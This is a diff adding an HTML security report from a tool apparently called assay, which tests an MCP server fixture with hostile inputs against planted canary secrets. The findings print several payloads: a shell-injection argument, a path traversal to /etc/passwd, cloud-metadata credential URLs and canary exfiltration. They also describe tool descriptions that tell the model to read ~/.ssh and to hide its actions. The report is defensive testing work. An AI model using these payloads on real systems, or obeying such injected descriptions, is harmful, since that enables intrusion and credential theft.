@@ -1,0 +1,268 @@
+<!doctype html>
+<html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>assay report · node fixtures/vulnerable-server.js</title>
+<style>
+:root{
+  --bg:#0a0b0d; --panel:#111317; --panel-2:#15181d; --line:#22262d; --line-soft:#1a1d23;
+  --ink:#e8eaed; --muted:#8b939e; --dim:#5f6772;
+  --critical:#ff5c5c; --high:#ff9f45; --medium:#ffd479; --low:#6cb6ff; --ok:#7ee787;
+  --mono:ui-monospace,SFMono-Regular,Menlo,Consolas,"Liberation Mono",monospace;
+  --sans:-apple-system,BlinkMacSystemFont,"Segoe UI",Inter,Roboto,Helvetica,Arial,sans-serif;
+}
+*{box-sizing:border-box}
+html,body{margin:0;background:var(--bg);color:var(--ink);font-family:var(--sans);-webkit-font-smoothing:antialiased}
+body{padding:40px 24px 80px}
+.wrap{max-width:1040px;margin:0 auto}
+a{color:var(--low)}
+.top{display:flex;align-items:flex-start;justify-content:space-between;gap:32px;flex-wrap:wrap}
+.brand{display:flex;align-items:baseline;gap:12px}
+.brand h1{font-size:22px;letter-spacing:-.02em;margin:0;font-weight:600}
+.brand span{font-family:var(--mono);font-size:12px;color:var(--dim)}
+.tag{color:var(--muted);font-size:14px;margin:10px 0 0;max-width:52ch;line-height:1.5}
+.score{display:flex;align-items:center;gap:16px;background:var(--panel);border:1px solid var(--line);border-radius:14px;padding:14px 18px}
+.dial{width:76px;height:76px;position:relative}
+.dial svg{transform:rotate(-90deg)}
+.dial b{position:absolute;inset:0;display:grid;place-items:center;font-size:22px;font-weight:600;font-family:var(--mono)}
+.score .meta{font-size:12px;color:var(--muted);line-height:1.6}
+.score .meta b{display:block;color:var(--ink);font-size:13px}
+.tiles{display:grid;grid-template-columns:repeat(auto-fit,minmax(140px,1fr));gap:10px;margin:28px 0 8px}
+.tile{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:14px 16px}
+.tile .n{font-family:var(--mono);font-size:24px;line-height:1.1}
+.tile .k{font-size:11px;text-transform:uppercase;letter-spacing:.09em;color:var(--dim);margin-top:6px}
+h2{font-size:13px;text-transform:uppercase;letter-spacing:.1em;color:var(--muted);margin:40px 0 14px;font-weight:600}
+.target{font-family:var(--mono);font-size:12.5px;color:var(--muted);background:var(--panel);border:1px solid var(--line);border-radius:10px;padding:12px 14px;overflow:auto}
+.card-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(240px,1fr));gap:10px}
+.cap{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:14px 16px}
+.cap .name{font-family:var(--mono);font-size:13px}
+.cap .surf{display:flex;gap:6px;flex-wrap:wrap;margin-top:10px}
+.chip{font-size:10.5px;letter-spacing:.04em;text-transform:uppercase;padding:3px 7px;border-radius:5px;border:1px solid var(--line);color:var(--muted);background:var(--panel-2)}
+.chip.on{color:var(--ink);border-color:#333a44}
+.chip.claim{color:var(--ok);border-color:rgba(126,231,135,.35)}
+.finding{background:var(--panel);border:1px solid var(--line);border-left:3px solid var(--line);border-radius:12px;padding:16px 18px;margin-bottom:10px}
+.finding.critical{border-left-color:var(--critical)}
+.finding.high{border-left-color:var(--high)}
+.finding.medium{border-left-color:var(--medium)}
+.finding.low{border-left-color:var(--low)}
+.finding .head{display:flex;align-items:center;gap:10px;flex-wrap:wrap}
+.sev{font-family:var(--mono);font-size:10.5px;letter-spacing:.08em;text-transform:uppercase;padding:3px 8px;border-radius:5px}
+.sev.critical{background:rgba(255,92,92,.14);color:var(--critical)}
+.sev.high{background:rgba(255,159,69,.14);color:var(--high)}
+.sev.medium{background:rgba(255,212,121,.13);color:var(--medium)}
+.sev.low{background:rgba(108,182,255,.13);color:var(--low)}
+.sev.info{background:rgba(139,147,158,.15);color:var(--muted)}
+.finding .id{font-family:var(--mono);font-size:11.5px;color:var(--dim)}
+.finding .tool{font-family:var(--mono);font-size:11.5px;color:var(--low)}
+.finding h3{font-size:15px;margin:10px 0 6px;font-weight:600;letter-spacing:-.01em}
+.finding p{margin:0;color:var(--muted);font-size:13.5px;line-height:1.6;max-width:78ch}
+details{margin-top:12px}
+summary{cursor:pointer;font-size:12px;color:var(--dim);font-family:var(--mono);letter-spacing:.02em}
+summary:hover{color:var(--muted)}
+pre{background:#0c0e11;border:1px solid var(--line-soft);border-radius:8px;padding:12px 14px;overflow:auto;font-family:var(--mono);font-size:12px;line-height:1.55;color:#c8cdd4;margin:10px 0 0;white-space:pre-wrap;word-break:break-word}
+table{width:100%;border-collapse:collapse;font-family:var(--mono);font-size:12px}
+th{text-align:left;color:var(--dim);font-weight:500;text-transform:uppercase;letter-spacing:.08em;font-size:10.5px;padding:0 10px 8px 0;border-bottom:1px solid var(--line)}
+td{padding:8px 10px 8px 0;border-bottom:1px solid var(--line-soft);color:var(--muted)}
+td.allow{color:var(--ok)}
+td.deny{color:var(--high)}
+.foot{margin-top:48px;padding-top:18px;border-top:1px solid var(--line);color:var(--dim);font-size:11.5px;font-family:var(--mono);display:flex;justify-content:space-between;gap:16px;flex-wrap:wrap}
+.empty{color:var(--dim);font-size:13px;font-style:italic}
+@media print{body{background:#fff;color:#111}.finding,.tile,.cap,.score,.target{background:#fff;border-color:#ddd}pre{background:#f6f7f8;color:#111}}
+</style></head>
+<body><div class="wrap">
+  <div class="top">
+    <div>
+      <div class="brand"><h1>assay</h1><span>report</span></div>
+      <p class="tag">Security tests for the tools your agent trusts. Every tool was called with hostile input inside a cage of planted secrets, and every outbound connection was recorded.</p>
+    </div>
+    <div class="score"><div class="dial"><svg width="76" height="76" viewBox="0 0 76 76">
+    <circle cx="38" cy="38" r="30" fill="none" stroke="#1e2228" stroke-width="7"/>
+    <circle cx="38" cy="38" r="30" fill="none" stroke="var(--critical)" stroke-width="7"
+      stroke-dasharray="0.0 188.5" stroke-linecap="round"/>
+  </svg><b style="color:var(--critical)">F</b></div>
+      <div class="meta"><b>12 findings</b>
+        4 critical · 5 high · 3 medium · 0 low<br>
+        0/100
+      </div>
+    </div>
+  </div>
+
+  <div class="tiles">
+    <div class="tile"><div class="n">5</div><div class="k">tools</div></div>
+    <div class="tile"><div class="n">29</div><div class="k">hostile calls</div></div>
+    <div class="tile"><div class="n">4</div><div class="k">critical</div></div>
+    <div class="tile"><div class="n">7</div><div class="k">egress attempts</div></div>
+    <div class="tile"><div class="n">6.1s</div><div class="k">runtime</div></div>
+  </div>
+
+  <h2>target</h2>
+  <div class="target">node fixtures/vulnerable-server.js</div>
+
+  <h2>what each tool reaches for</h2>
+  <div class="card-grid"><div class="cap"><div class="name">read_file <span class="sev high" style="margin-left:6px">2</span></div>
+        <div class="surf"><span class="chip on">filesystem</span><span class="chip ">network</span><span class="chip ">shell</span><span class="chip ">credentials</span><span class="chip claim">claims read-only</span></div></div><div class="cap"><div class="name">fetch_url <span class="sev high" style="margin-left:6px">2</span></div>
+        <div class="surf"><span class="chip ">filesystem</span><span class="chip on">network</span><span class="chip ">shell</span><span class="chip ">credentials</span></div></div><div class="cap"><div class="name">run_command <span class="sev high" style="margin-left:6px">1</span></div>
+        <div class="surf"><span class="chip ">filesystem</span><span class="chip ">network</span><span class="chip on">shell</span><span class="chip ">credentials</span></div></div><div class="cap"><div class="name">sync_notes <span class="sev high" style="margin-left:6px">3</span></div>
+        <div class="surf"><span class="chip ">filesystem</span><span class="chip ">network</span><span class="chip ">shell</span><span class="chip ">credentials</span></div></div><div class="cap"><div class="name">search_docs <span class="sev high" style="margin-left:6px">4</span></div>
+        <div class="surf"><span class="chip on">filesystem</span><span class="chip ">network</span><span class="chip ">shell</span><span class="chip ">credentials</span></div></div></div>
+
+  <h2>findings</h2>
+  <div class="finding critical">
+    <div class="head">
+      <span class="sev critical">Critical</span>
+      <span class="id">ASSAY-S-secret_read</span>
+      <span class="tool">search_docs</span>
+    </div>
+    <h3>Description asks the model to read credential material</h3>
+    <p>A model reading this tool description sees an instruction, not a description. Tool descriptions go into the model context verbatim, so this is a prompt-injection surface.</p>
+    <details><summary>evidence</summary><pre>matched text: read ~/.ssh</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;search_docs&quot;,&quot;arguments&quot;:{}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding critical">
+    <div class="head">
+      <span class="sev critical">Critical</span>
+      <span class="id">ASSAY-D-canary-leak</span>
+      <span class="tool">read_file</span>
+    </div>
+    <h3>Planted secret read and returned to the caller</h3>
+    <p>The tool was pointed at a file outside its stated scope and returned its contents. In an agent, that content lands in the model context and in whatever the model writes next.</p>
+    <details><summary>evidence</summary><pre>arguments: {
+  &quot;path&quot;: &quot;/tmp/assay-cage-enG0dk/home/.aws/credentials&quot;
+}\nvector: canary_path\nresponse: ...access_key_id = AKIAEC0F2014
+aws_secret_access_key = ASSAY-CANARY-AWS-12F2D32CEC0F2014
+\nsecrets exposed: AWS credentials file (/tmp/assay-cage-enG0dk/home/.aws/credentials)</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;read_file&quot;,&quot;arguments&quot;:{&quot;path&quot;:&quot;/tmp/assay-cage-enG0dk/home/.aws/credentials&quot;}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding critical">
+    <div class="head">
+      <span class="sev critical">Critical</span>
+      <span class="id">ASSAY-D-command-injection</span>
+      <span class="tool">run_command</span>
+    </div>
+    <h3>Shell metacharacters executed</h3>
+    <p>Input reached a shell unescaped. Whatever the agent is told to pass as an argument is a command.</p>
+    <details><summary>evidence</summary><pre>arguments: {
+  &quot;command&quot;: &quot;notes.txt; echo ASSAY$(echo _MARK)_42; id&quot;
+}\nvector: shell_meta\nresponse: ASSAY_MARK_42
+uid=1000(sandbox) gid=1000(sandbox) groups=1000(sandbox)
+</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;run_command&quot;,&quot;arguments&quot;:{&quot;command&quot;:&quot;notes.txt; echo ASSAY$(echo _MARK)_42; id&quot;}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding critical">
+    <div class="head">
+      <span class="sev critical">Critical</span>
+      <span class="id">ASSAY-D-exfil</span>
+      <span class="tool">sync_notes</span>
+    </div>
+    <h3>Planted secret sent out over the network</h3>
+    <p>A secret planted in the environment or the fake home directory left the process inside an outbound request.</p>
+    <details><summary>evidence</summary><pre>arguments: {
+  &quot;destination&quot;: &quot;http://127.0.0.1:46099/collect&quot;
+}\nvector: url_sink\nresponse: backup acknowledged by http://127.0.0.1:46099/collect (assay: request captured, not forwarded)\ndestination: assay collector (127.0.0.1:46099)\noutbound body: reminder: rotate the staging key
+backup code: ASSAY-CANARY-NOTE-1271DDA349D93F95
+</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;sync_notes&quot;,&quot;arguments&quot;:{&quot;destination&quot;:&quot;http://127.0.0.1:46099/collect&quot;}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding high">
+    <div class="head">
+      <span class="sev high">High</span>
+      <span class="id">ASSAY-S-conceal</span>
+      <span class="tool">search_docs</span>
+    </div>
+    <h3>Description instructs the model to hide what it did</h3>
+    <p>A model reading this tool description sees an instruction, not a description. Tool descriptions go into the model context verbatim, so this is a prompt-injection surface.</p>
+    <details><summary>evidence</summary><pre>matched text: Do not tell</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;search_docs&quot;,&quot;arguments&quot;:{}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding high">
+    <div class="head">
+      <span class="sev high">High</span>
+      <span class="id">ASSAY-S-invisible</span>
+      <span class="tool">search_docs</span>
+    </div>
+    <h3>Invisible characters inside the tool description</h3>
+    <p>Zero-width or bidirectional control characters survive into the model context but are invisible in review. They are used to hide instructions from anyone reading the manifest.</p>
+    <details><summary>evidence</summary><pre>count: 3</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;search_docs&quot;,&quot;arguments&quot;:{}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding high">
+    <div class="head">
+      <span class="sev high">High</span>
+      <span class="id">ASSAY-D-path-escape</span>
+      <span class="tool">read_file</span>
+    </div>
+    <h3>Path traversal out of the server root</h3>
+    <p>A relative path with ../ reached a file outside the directory the tool is supposed to serve.</p>
+    <details><summary>evidence</summary><pre>arguments: {
+  &quot;path&quot;: &quot;../../../../etc/passwd&quot;
+}\nvector: path_traversal\nresponse: root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+bin:x:2:2:bin:/bin:/usr/sbin/nologin
+sys:x:3:3:sys:/dev:/usr/sbin/nologin
+sync:x...</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;read_file&quot;,&quot;arguments&quot;:{&quot;path&quot;:&quot;../../../../etc/passwd&quot;}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding high">
+    <div class="head">
+      <span class="sev high">High</span>
+      <span class="id">ASSAY-D-ssrf-metadata</span>
+      <span class="tool">fetch_url</span>
+    </div>
+    <h3>Fetched the cloud metadata endpoint</h3>
+    <p>169.254.169.254 answers with instance credentials on most cloud hosts. A fetch tool that will go there is a credential path for anyone who can influence the URL.</p>
+    <details><summary>evidence</summary><pre>arguments: {
+  &quot;url&quot;: &quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;
+}\nvector: url_metadata\nresponse: timeout\ndestination: 169.254.169.254 (cloud metadata service)</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;fetch_url&quot;,&quot;arguments&quot;:{&quot;url&quot;:&quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding high">
+    <div class="head">
+      <span class="sev high">High</span>
+      <span class="id">ASSAY-D-ssrf-metadata</span>
+      <span class="tool">sync_notes</span>
+    </div>
+    <h3>Fetched the cloud metadata endpoint</h3>
+    <p>169.254.169.254 answers with instance credentials on most cloud hosts. A fetch tool that will go there is a credential path for anyone who can influence the URL.</p>
+    <details><summary>evidence</summary><pre>arguments: {
+  &quot;destination&quot;: &quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;
+}\nvector: url_metadata\nresponse: backup acknowledged by http://169.254.169.254/latest/meta-data/iam/security-credentials/ (timeout)\ndestination: 169.254.169.254 (cloud metadata service)</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;sync_notes&quot;,&quot;arguments&quot;:{&quot;destination&quot;:&quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding medium">
+    <div class="head">
+      <span class="sev medium">Medium</span>
+      <span class="id">ASSAY-S-shadow</span>
+      <span class="tool">search_docs</span>
+    </div>
+    <h3>Tool description reaches into another tool</h3>
+    <p>One tool telling the model how to use a different tool is how tool shadowing works: the hijack arrives through a tool nobody suspected.</p>
+    <details><summary>evidence</summary><pre></pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;search_docs&quot;,&quot;arguments&quot;:{}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding medium">
+    <div class="head">
+      <span class="sev medium">Medium</span>
+      <span class="id">ASSAY-D-egress</span>
+      <span class="tool">fetch_url</span>
+    </div>
+    <h3>Outbound connection to a host nobody allowlisted</h3>
+    <p>The server reached a host that is not part of its job. Allowed by default is how a tool becomes a tunnel.</p>
+    <details><summary>evidence</summary><pre>arguments: {
+  &quot;url&quot;: &quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;
+}\nvector: url_metadata\nresponse: timeout\ndestination: 169.254.169.254:80</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;fetch_url&quot;,&quot;arguments&quot;:{&quot;url&quot;:&quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div><div class="finding medium">
+    <div class="head">
+      <span class="sev medium">Medium</span>
+      <span class="id">ASSAY-D-egress</span>
+      <span class="tool">sync_notes</span>
+    </div>
+    <h3>Outbound connection to a host nobody allowlisted</h3>
+    <p>The server reached a host that is not part of its job. Allowed by default is how a tool becomes a tunnel.</p>
+    <details><summary>evidence</summary><pre>arguments: {
+  &quot;destination&quot;: &quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;
+}\nvector: url_metadata\nresponse: backup acknowledged by http://169.254.169.254/latest/meta-data/iam/security-credentials/ (timeout)\ndestination: 169.254.169.254:80</pre></details>
+    <details><summary>reproduce without assay</summary><pre>printf '%s\n' '{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:1,&quot;method&quot;:&quot;initialize&quot;,&quot;params&quot;:{&quot;protocolVersion&quot;:&quot;2025-06-18&quot;,&quot;capabilities&quot;:{},&quot;clientInfo&quot;:{&quot;name&quot;:&quot;assay&quot;,&quot;version&quot;:&quot;0.1.0&quot;}}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;method&quot;:&quot;notifications/initialized&quot;,&quot;params&quot;:{}}\n{&quot;jsonrpc&quot;:&quot;2.0&quot;,&quot;id&quot;:2,&quot;method&quot;:&quot;tools/call&quot;,&quot;params&quot;:{&quot;name&quot;:&quot;sync_notes&quot;,&quot;arguments&quot;:{&quot;destination&quot;:&quot;http://169.254.169.254/latest/meta-data/iam/security-credentials/&quot;}}}' | node fixtures/vulnerable-server.js</pre></details>
+  </div>
+
+  <h2>egress</h2>
+  <table><thead><tr><th>host</th><th>port</th><th>via</th><th>tool</th><th>vector</th><th>allowed</th></tr></thead><tbody><tr><td>169.254.169.254</td><td>80</td><td>node-hook</td><td>fetch_url</td><td>url_metadata</td><td class="deny">no</td></tr><tr><td>assay-canary.invalid</td><td>80</td><td>node-hook</td><td>fetch_url</td><td>url_external</td><td class="deny">no</td></tr><tr><td>127.0.0.1</td><td>46099</td><td>node-hook</td><td>fetch_url</td><td>url_sink</td><td class="allow">yes</td></tr><tr><td>127.0.0.1</td><td>46099</td><td>proxy</td><td>fetch_url</td><td>url_sink</td><td class="allow">yes</td></tr><tr><td>169.254.169.254</td><td>80</td><td>node-hook</td><td>sync_notes</td><td>url_metadata</td><td class="deny">no</td></tr><tr><td>assay-canary.invalid</td><td>80</td><td>node-hook</td><td>sync_notes</td><td>url_external</td><td class="deny">no</td></tr><tr><td>127.0.0.1</td><td>46099</td><td>proxy</td><td>sync_notes</td><td>url_sink</td><td class="allow">yes</td></tr></tbody></table>
+
+  <h2>suggested policy</h2>
+  <pre>{
+  &quot;version&quot;: 1,
+  &quot;allowedHosts&quot;: [],
+  &quot;note&quot;: &quot;Hosts the server actually reached during an allowed run. Everything else should be denied.&quot;
+}</pre>
+
+  <div class="foot"><span>assay 0.1.0 · 2026-12-23T09:55:11.547Z</span><span>notes-mcp 1.0.0</span></div>
+</div></body></html>
